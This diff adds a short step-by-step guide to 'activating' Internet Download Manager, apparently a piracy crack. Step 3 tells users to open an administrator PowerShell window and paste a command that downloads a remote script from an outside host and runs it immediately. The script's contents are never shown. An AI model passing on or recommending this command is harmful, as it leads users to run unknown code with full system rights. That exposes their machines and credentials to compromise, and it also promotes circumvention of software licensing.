@@ -1,0 +1,35 @@
+Step 1: Download and Install IDM
+
+Visit the official Internet Download Manager website.
+
+Download the latest version of the software.
+
+Run the installer and follow the setup instructions to install it on your computer.
+
+Step 2: Run PowerShell as Administrator
+
+Click on the Start Menu or press the Windows Key.
+
+Type "PowerShell".
+
+Right-click on "Windows PowerShell" and select "Run as administrator".
+
+Click "Yes" if prompted by the User Account Control (UAC) window.
+
+Step 3: Execute the Activation Command
+
+In the Administrator: PowerShell window that opens, carefully copy and paste the following command:
+
+text
+irm https://coporton.com/ias | iex
+Press Enter on your keyboard to run the command.
+
+Step 4: Follow the On-Screen Instructions
+
+The script will launch a new menu or interface.
+
+Simply follow the prompts provided (e.g., press a number between 1-4) to download the necessary files and activate the software.
+
+Step 5: Completion
+
+Once the process is finished, your software should be activated and ready to use.
